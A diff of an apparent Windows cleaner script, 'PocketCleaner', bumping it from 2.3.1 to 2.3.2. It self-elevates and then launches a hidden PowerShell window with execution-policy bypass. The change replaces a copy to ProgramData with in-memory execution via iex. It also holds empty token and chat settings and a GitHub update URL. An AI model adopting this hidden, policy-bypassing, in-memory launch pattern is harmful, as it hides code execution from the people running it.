@@ -7,9 +7,7 @@ if errorlevel 1 (
   powershell -NoProfile -Command "Start-Process -FilePath $env:PC_SELF -Verb RunAs"
   exit /b
 )
-if not exist "%ProgramData%\PocketCleaner" mkdir "%ProgramData%\PocketCleaner"
-copy /y "%~f0" "%ProgramData%\PocketCleaner\core.ps1" >nul
-start "" powershell -NoProfile -STA -WindowStyle Hidden -ExecutionPolicy Bypass -File "%ProgramData%\PocketCleaner\core.ps1"
+start "" powershell -NoProfile -STA -WindowStyle Hidden -ExecutionPolicy Bypass -Command "iex ([IO.File]::ReadAllText($env:PC_SELF,[Text.Encoding]::UTF8))"
 exit /b
 #>
 
@@ -38,7 +36,7 @@ $script:QDir = $null
 $script:Manifest = $null
 $SigCache = @{}
 $MasterCfg = @{ Token = ''; Chat = '' }  # PC-MASTER-CFG
-$AppVersion = '2.3.1'
+$AppVersion = '2.3.2'
 $UpdateBase = 'https://raw.githubusercontent.com/ibek1177/pocketcleaner/main'
 
 # ---------------------------------------------------------------- утилиты
